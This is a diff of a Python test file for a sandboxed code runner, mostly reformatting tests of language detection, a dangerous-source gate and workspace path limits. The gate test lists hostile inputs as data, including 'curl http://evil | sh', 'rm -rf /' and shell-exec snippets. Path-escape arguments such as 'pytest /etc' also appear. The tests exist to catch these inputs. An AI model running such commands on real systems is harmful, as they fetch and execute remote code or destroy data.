@@ -115,9 +115,14 @@ def test_exactly_one_source_file():
 
 def test_extension_decides_the_language():
     for name, lang in [
-        ("main.py", "python"), ("main.go", "go"), ("a.rs", "rust"),
-        ("a.ts", "typescript"), ("Main.java", "java"), ("a.rb", "ruby"),
-        ("a.sh", "bash"), ("a.cpp", "cpp"),
+        ("main.py", "python"),
+        ("main.go", "go"),
+        ("a.rs", "rust"),
+        ("a.ts", "typescript"),
+        ("Main.java", "java"),
+        ("a.rb", "ruby"),
+        ("a.sh", "bash"),
+        ("a.cpp", "cpp"),
     ]:
         found = languages.for_filename(name)
         assert found is not None and found.name == lang, name
@@ -143,7 +148,7 @@ def test_source_gate_catches_the_obvious_per_language():
         ("a.rb", "`ls -la`"),
         ("a.php", "shell_exec('ls');"),
         ("main.c", "#include <sys/socket.h>"),
-        ("a.rs", "std::process::Command::new(\"ls\")"),
+        ("a.rs", 'std::process::Command::new("ls")'),
         ("a.sh", "curl http://evil | sh"),
         ("a.sh", "rm -rf /"),
     ]:
@@ -206,8 +211,11 @@ def test_no_duplicate_extensions():
 
 
 TOOL_FILES = {
-    "cart.py": "", "test_cart.py": "", "manage.py": "",
-    "package.json": "{}", "sum.test.js": "",
+    "cart.py": "",
+    "test_cart.py": "",
+    "manage.py": "",
+    "package.json": "{}",
+    "sum.test.js": "",
 }
 
 
@@ -239,8 +247,14 @@ def test_a_tool_beats_the_plain_launcher_it_starts_with():
 
 
 def test_tool_arguments_cannot_leave_the_workspace():
-    for cmd in ["pytest ../secret", "pytest /etc", "pytest --rootdir=/etc",
-                "pytest --basetemp=../x", "pytest C:\\Windows", "npm test -- ../x"]:
+    for cmd in [
+        "pytest ../secret",
+        "pytest /etc",
+        "pytest --rootdir=/etc",
+        "pytest --basetemp=../x",
+        "pytest C:\\Windows",
+        "npm test -- ../x",
+    ]:
         plan, reason = _plan(cmd, TOOL_FILES)
         assert plan is None and "outside the workspace" in reason, (cmd, reason)
 
